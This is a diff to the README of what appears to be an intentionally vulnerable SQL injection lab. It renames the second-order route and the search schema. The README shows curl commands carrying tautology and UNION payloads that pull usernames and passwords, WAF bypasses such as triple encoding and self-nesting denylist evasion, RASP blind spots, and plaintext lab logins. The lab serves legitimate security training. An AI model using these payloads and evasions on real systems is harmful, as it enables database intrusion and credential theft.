@@ -54,7 +54,7 @@ whole run can be pinned with the matching env var (`SQL_IMPL`, `XSS_ENCODING`, �
 | `?split=` | `on` · (absent) | rejoin ALL `q` params into one term (HTTP parameter fragmentation), then feed the concat sink | 3 (HPF) |
 
 Routes that reach the DB: `GET /search?q=` and `POST /login` (and their `/api/*`
-twins). `GET /profile/<id>` is a parameterized control route. `/myteam` is the
+twins). `GET /profile` is a parameterized control route. `/feed` is the
 **second-order** sink (reference §1.4 / §2.4 limit).
 
 ---
@@ -100,7 +100,7 @@ python3 /scripts/blind_extract.py           # boolean/time blind, char-by-char e
 - **Stacked** (§1.2) and **error-based** are *negative results here* (PyMySQL sends one
   statement; the app hides DB errors) — documented, expected, and shown by the scripts.
 - **Second-order** (§1.4): store a value via the parameterized profile write, then hit
-  `/myteam`, which rebuilds a query from the stored value. Injection fires at *use*, not
+  `/feed`, which rebuilds a query from the stored value. Injection fires at *use*, not
   *input*.
 
 ### 4.2 Defenses and the evasion that beats each (reference §2–§3)
@@ -115,7 +115,7 @@ python3 /scripts/model_bypasses.py  # charset + structural-detector models, with
 | Parameterized query (2.1) | `?impl=param` neutralizes every value payload | `?sort=` / `?id=` — non-parameterizable positions (§3) |
 | Input sanitization (2.2) | allowlist rejects the field | denylist self-nesting (`UNUNIONION`), escape vs numeric context, second-order |
 | WAF / CRS (2.3) | `:80` 403s recognizable payloads (incl. **double**-encoding — CRS decodes 2 layers) | **triple**-encoding + `?decode=triple` out-decodes the WAF by one layer (§3) |
-| RASP (2.4) | `?rasp=block` 403s any input that added query structure | second-order (`/myteam`) and in-DB dynamic SQL (`impl=proc`) — both uninstrumented by design |
+| RASP (2.4) | `?rasp=block` 403s any input that added query structure | second-order (`/feed`) and in-DB dynamic SQL (`impl=proc`) — both uninstrumented by design |
 | Least privilege (2.5) | `LOAD_FILE` returns NULL | UNION on in-scope tables still extracts |
 
 ### 4.4 RASP structural detector (reference §2.4)
@@ -127,10 +127,10 @@ enforcing WAF doesn't 403 the payload before it reaches the app:
 ```bash
 P=http://172.30.0.10:8080
 curl -sG "$P/search" --data-urlencode "q=' OR '1'='1" --data-urlencode rasp=block -o /dev/null -w '%{http_code}\n'  # 403 (blocked)
-curl -sG "$P/search" --data-urlencode "q=Alice"       --data-urlencode rasp=block | grep -c /records/           # benign -> rows
-curl -sG "$P/search" --data-urlencode "q=' OR '1'='1" --data-urlencode rasp=detect | grep -c /records/          # detect: runs, logged
+curl -sG "$P/search" --data-urlencode "q=SQL"         --data-urlencode rasp=block | grep -c /questions/         # benign -> rows
+curl -sG "$P/search" --data-urlencode "q=' OR '1'='1" --data-urlencode rasp=detect | grep -c /questions/        # detect: runs, logged
 # Documented misses (RASP slips, by design — see rasp.py): second-order and in-DB SQL
-curl -sG "$P/myteam"  --data-urlencode rasp=block            # second-order still injects
+curl -sG "$P/feed"    --data-urlencode rasp=block            # second-order still injects
 curl -sG "$P/search" --data-urlencode "q=zzz' UNION SELECT id,username,password,title,department,bio,status FROM users-- -" --data-urlencode impl=proc --data-urlencode rasp=block  # proc still injects
 tail /shared/rasp_audit.log   # JSON verdicts: intended_shape vs final_shape
 ```
@@ -198,6 +198,6 @@ is the measurement.
 ## 6. Credentials & schema quick-reference
 
 - Logins: `alice`/`alicepw`, `bob`/`bobpw`, `carol`/`carolpw` (app DB user: `portal`).
-- `directory` search selects **7** columns (`id,name,title,department,email,phone,location`)
+- `questions` search selects **7** columns (`id,title,body,author,tags,score,created_at`)
   — UNION payloads must supply 7.
-- Comment style in the browser: `-- -` (dash space dash); don't use `#` in the URL bar.
+- SQL-comment style in the browser: `-- -` (dash space dash); don't use `#` in the URL bar.
